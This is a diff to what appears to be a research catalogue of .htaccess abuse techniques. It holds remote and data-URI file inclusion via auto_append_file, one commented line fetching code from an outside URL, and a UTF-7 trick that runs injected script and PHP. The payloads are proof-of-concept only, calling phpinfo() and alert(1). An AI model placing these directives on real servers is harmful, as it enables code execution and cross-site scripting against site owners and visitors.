@@ -23,12 +23,25 @@ index.php: (empty)
 
 ## Example 1c: (direct/remote) file inclusion
 
+index.php: (empty)
+
 .htaccess:
 
     php_flag allow_url_include 1
     php_value auto_append_file data://text/plain;base64,PD9waHAgcGhwaW5mbygpOw==
     #php_value auto_append_file data://text/plain,%3C%3Fphp+phpinfo%28%29%3B
     #php_value auto_append_file https://sektioneins.de/evil-code.txt
+
+## Example 1d: XSS and PHP code execution with UTF-7
+
+index.php: (empty)
+
+.htaccess:
+
+    php_flag zend.multibyte 1
+    php_value zend.script_encoding "UTF-7"
+    php_value auto_append_file .htaccess
+    #+ADw-script+AD4-alert(1)+ADsAPA-/script+AD4 #+ADw?php phpinfo()+ADs
 
 ## Example 2a: XSS via error message link
 
